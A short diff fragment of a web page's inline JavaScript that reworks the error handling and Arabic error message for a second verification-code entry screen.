-            showStep(stepCode2);
-            document.getElementById('code2Input').value = '';
-            showAlert('هناك خطأ ما، المرجو التأكد من الكود.');
+            showScreen('screen-code2');
+            document.getElementById('inp-code-2').value = '';
+            document.getElementById('err-code-2').textContent = 'هناك خطأ ما المرجو التأكد من الكود';
           }
         );
-      } catch (err) {
-        showStep(stepCode2);
-        showAlert(err.message);
+      } catch (e) {
+        showScreen('screen-code2');
+        errEl.textContent = '❌ ' + e.message;
+      } finally {
+        btn.disabled = false;
       }
-    });
+    }
   </script>
 </body>
 </html>
